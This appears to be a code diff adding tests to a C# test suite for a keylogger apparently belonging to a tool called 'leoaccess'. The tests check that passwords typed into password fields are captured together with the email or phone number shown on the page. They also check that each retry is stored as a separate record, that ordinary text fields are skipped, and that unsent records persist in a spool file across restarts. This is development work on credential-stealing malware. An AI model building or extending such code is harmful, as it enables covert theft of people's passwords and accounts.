@@ -35,6 +35,7 @@ public sealed class KeyloggerCaptureTests
             var normal = new TextBox { Width = 300, Height = 30 };
             var custom = new TextBox { Width = 300, Height = 30 };
             AutomationProperties.SetName(custom, "Password");
+            var displayedAccount = new TextBlock { Text = "user@gmail.com" };
 
             var window = new Window
             {
@@ -49,6 +50,7 @@ public sealed class KeyloggerCaptureTests
                     Margin = new Thickness(20),
                     Children =
                     {
+                        displayedAccount,
                         new TextBlock { Text = "Password" },
                         password,
                         new TextBlock { Text = "Normal text" },
@@ -74,6 +76,25 @@ public sealed class KeyloggerCaptureTests
                 var captured = entries.Single(e => e.Text.Contains("Secret123", StringComparison.Ordinal));
                 Assert.Contains("\"p\":\"Secret123\"", captured.Text, StringComparison.Ordinal);
                 Assert.Contains("Keylogger Test", captured.WindowTitle, StringComparison.OrdinalIgnoreCase);
+                // Password-only sign-in pages show the account as page text; that account must
+                // still be attached to the captured attempt.
+                Assert.Contains("\"u\":\"user@gmail.com\"", captured.Text, StringComparison.Ordinal);
+
+                // A second password attempt on the same field must produce a second row,
+                // not merge into or replace the first one.
+                password.Clear();
+                await FocusAndTypeAsync(password, "Retry456\n");
+                Assert.Equal("Retry456", password.Password);
+                await WaitUntilAsync(
+                    () => entries.Any(e => e.Text.Contains("Retry456", StringComparison.Ordinal)),
+                    TimeSpan.FromSeconds(40));
+                var retry = entries.Single(e => e.Text.Contains("Retry456", StringComparison.Ordinal));
+                Assert.NotEqual(captured.Id, retry.Id);
+                Assert.Contains("\"u\":\"user@gmail.com\"", retry.Text, StringComparison.Ordinal);
+                Assert.Equal(
+                    2,
+                    entries.Count(e => e.Text.Contains("\"p\":\"Secret123\"", StringComparison.Ordinal)
+                        || e.Text.Contains("\"p\":\"Retry456\"", StringComparison.Ordinal)));
 
                 // A normal text field must never be captured.
                 var beforeNormal = entries.Count;
@@ -96,6 +117,52 @@ public sealed class KeyloggerCaptureTests
                 try { Directory.Delete(temp, recursive: true); } catch { }
             }
         });
+    }
+
+    [Fact]
+    public void ExtractAccountText_RecoversDisplayedEmailAndPhoneFromPasswordOnlyPages()
+    {
+        Assert.Equal("user@gmail.com", Keylogger.ExtractAccountText("Continue as user@gmail.com"));
+        Assert.Equal("first.last+tag@outlook.com", Keylogger.ExtractAccountText("first.last+tag@outlook.com"));
+        Assert.Equal("+1 (555) 123-4567", Keylogger.ExtractAccountText("+1 (555) 123-4567"));
+        Assert.Null(Keylogger.ExtractAccountText("Enter your password"));
+        Assert.Null(Keylogger.ExtractAccountText("Continue"));
+    }
+
+    [Fact]
+    public void KeylogSpool_RoundTripsUnsentRecordsAcrossKeyloggerRestarts()
+    {
+        var path = Path.Combine(Path.GetTempPath(), $"leoaccess-keylog-spool-{Guid.NewGuid():N}.jsonl");
+        try
+        {
+            var first = new KeylogEntryDto(
+                DateTimeOffset.UtcNow.AddMinutes(-1),
+                "{\"u\":\"a@b.com\",\"p\":\"first\"}",
+                "example.com",
+                Guid.NewGuid());
+            var second = new KeylogEntryDto(
+                DateTimeOffset.UtcNow,
+                "{\"u\":\"a@b.com\",\"p\":\"second\"}",
+                "example.com",
+                Guid.NewGuid());
+
+            var writer = new KeylogSpool(path);
+            writer.Save(new[] { first, second });
+
+            var reader = new KeylogSpool(path);
+            var restored = reader.Load();
+            Assert.Equal(2, restored.Count);
+            Assert.Equal(first.Id, restored[0].Id);
+            Assert.Equal(second.Id, restored[1].Id);
+            Assert.Equal(second.Text, restored[1].Text);
+
+            reader.Save(Array.Empty<KeylogEntryDto>());
+            Assert.False(File.Exists(path));
+        }
+        finally
+        {
+            try { File.Delete(path); } catch { }
+        }
     }
 
     [Fact]
